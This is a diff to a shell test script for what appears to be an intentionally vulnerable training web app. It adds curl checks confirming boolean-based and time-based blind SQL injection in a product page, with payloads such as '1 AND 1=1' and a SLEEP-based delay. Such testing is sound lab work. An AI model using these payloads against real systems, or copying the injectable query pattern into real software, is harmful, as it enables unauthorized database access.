@@ -40,6 +40,20 @@ union_response="$(curl --fail --silent --show-error --get --data-urlencode "id=$
 printf '%s' "$union_response" | grep -Fq 'SQL Union Item'
 printf '%s' "$union_response" | grep -Fq 'UNION_INJECTION_CONFIRMED'
 
+echo 'Checking Boolean-based blind SQL injection in numeric product detail'
+true_id_status="$(curl --silent --show-error --output /dev/null --write-out '%{http_code}' \
+    --get --data-urlencode 'id=1 AND 1=1' "$BASE_URL/product.php")"
+false_id_status="$(curl --silent --show-error --output /dev/null --write-out '%{http_code}' \
+    --get --data-urlencode 'id=1 AND 1=2' "$BASE_URL/product.php")"
+test "$true_id_status" = "200"
+test "$false_id_status" = "404"
+
+echo 'Checking Time-based blind SQL injection in numeric product detail'
+id_time_payload="1 AND IF(1=1,SLEEP(1)+1,1)"
+id_delayed_seconds="$(curl --silent --show-error --output /dev/null --write-out '%{time_total}' --max-time 8 \
+    --get --data-urlencode "id=$id_time_payload" "$BASE_URL/product.php")"
+awk -v elapsed="$id_delayed_seconds" 'BEGIN { if (elapsed < 0.8) exit 1 }'
+
 echo 'Checking normal customer SQL sign-in'
 customer_login_status="$(curl --silent --show-error --output /dev/null --write-out '%{http_code}' \
     --cookie-jar "$CUSTOMER_COOKIE_JAR" \
